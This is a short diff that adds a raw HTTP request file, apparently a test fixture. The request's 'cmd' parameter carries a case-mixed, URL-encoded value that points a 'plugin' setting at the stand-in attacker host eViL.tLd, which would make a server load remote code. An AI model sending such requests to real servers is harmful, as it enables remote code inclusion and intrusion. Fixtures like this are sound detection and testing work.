@@ -1,0 +1,4 @@
+GET /a?cmd=pLuGiN%3DhTtP://eViL.tLd/P HTTP/1.1
+Host: demo.example.com
+Connection: close
+
